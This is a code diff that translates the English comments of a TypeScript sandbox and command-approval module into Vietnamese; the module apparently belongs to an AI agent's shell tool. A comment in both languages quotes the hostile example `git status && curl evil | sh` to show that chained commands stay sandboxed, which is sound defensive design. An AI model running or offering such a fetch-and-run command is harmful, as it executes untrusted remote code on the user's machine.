@@ -13,7 +13,7 @@ export type CommandPathReview = ReturnType<typeof reviewKnownSafePaths>;
 
 const APPROVED_PROGRAM_SESSION_LIMIT = 128;
 
-/** The current mode of the OS sandbox for stdin review: what a launched terminal must not exceed. */
+/** Chế độ hiện tại của OS sandbox dùng để xét stdin: giới hạn mà terminal đang chạy không được vượt qua. */
 export function currentSandboxMode(
   options: ToolDispatcherOptions,
 ): 'read-only' | 'workspace-write' | 'danger-full-access' {
@@ -21,13 +21,13 @@ export function currentSandboxMode(
   return !config.enabled ? 'danger-full-access' : config.readOnly ? 'read-only' : 'workspace-write';
 }
 
-/** Does the whole command consist of commands excluded from the sandbox (`sandbox.excludedCommands`)? */
+/** Kiểm tra toàn bộ lệnh có gồm các lệnh được loại trừ khỏi sandbox (`sandbox.excludedCommands`) không. */
 export function excludedFromSandbox(options: ToolDispatcherOptions, prepared: PreparedCommand): boolean {
   const config = sandboxConfig(options);
   if (!config.enabled || config.readOnly || !config.excludedCommands.length || prepared.escalation) return false;
   if (!prepared.runtime.capabilities?.().unsandboxed) return false;
-  // Only a command that parses into plain sub-commands, every one of them excluded, leaves the
-  // sandbox: `git status && curl evil | sh` stays sandboxed.
+  // Chỉ lệnh phân tích được thành các lệnh con đơn giản và mọi lệnh con đều được loại trừ mới chạy
+  // ngoài sandbox: `git status && curl evil | sh` vẫn nằm trong sandbox.
   const commands = prepared.classification?.commands;
   if (!commands?.length) return false;
   return commands.every(argv => {
@@ -87,7 +87,7 @@ export function rememberProgramSession(
     return;
   const identity = stdinLaunchIdentity(runtime.options, prepared, id);
   if (!identity) return;
-  // Finished sessions no longer confer authority. Bound the map even for alternate runtimes.
+  // Các phiên đã kết thúc không còn hiệu lực quyền. Giới hạn kích thước map ngay cả với runtime khác.
   for (const existing of runtime.approvedProgramSessions.keys()) {
     if (!prepared.runtime.session?.(existing)) runtime.approvedProgramSessions.delete(existing);
   }
@@ -97,7 +97,7 @@ export function rememberProgramSession(
   runtime.approvedProgramSessions.set(id, identity);
 }
 
-/** Exec policy for a launch, or stdin review for input to an owned session (ADR 0034, 0061). */
+/** Policy thực thi khi khởi chạy lệnh, hoặc xét stdin cho dữ liệu nhập vào phiên đang quản lý (ADR 0034, 0061). */
 export function commandDecision(
   runtime: AuthRuntime,
   prepared: PreparedCommand,
@@ -117,7 +117,7 @@ export function commandDecision(
         excluded: prepared.excluded === true,
         classification: prepared.classification,
       });
-  // Preserve hard denials and terminal transport (polls and interrupts).
+  // Giữ nguyên các chặn cứng và thao tác truyền tải terminal (thăm dò và ngắt).
   if (decision.effect !== 'ask') return decision;
   const tool = prepared.toolName ?? 'exec_command';
   const named = options.toolPolicy?.(tool);
@@ -154,7 +154,7 @@ export function commandDecision(
 
 export function commandGrant(prepared: PreparedCommand): string {
   const {command, file, runtimeId, executionKey, excluded, outsideCwd} = prepared;
-  // An in-root grant cannot substitute for consent to an external cwd after trust changes.
+  // Grant trong thư mục gốc không thể thay thế chấp thuận cho cwd bên ngoài sau khi thay đổi tin cậy.
   const scope =
     excluded || outsideCwd || prepared.safeTargets
       ? JSON.stringify([executionKey, Boolean(excluded), outsideCwd, prepared.safeTargets])
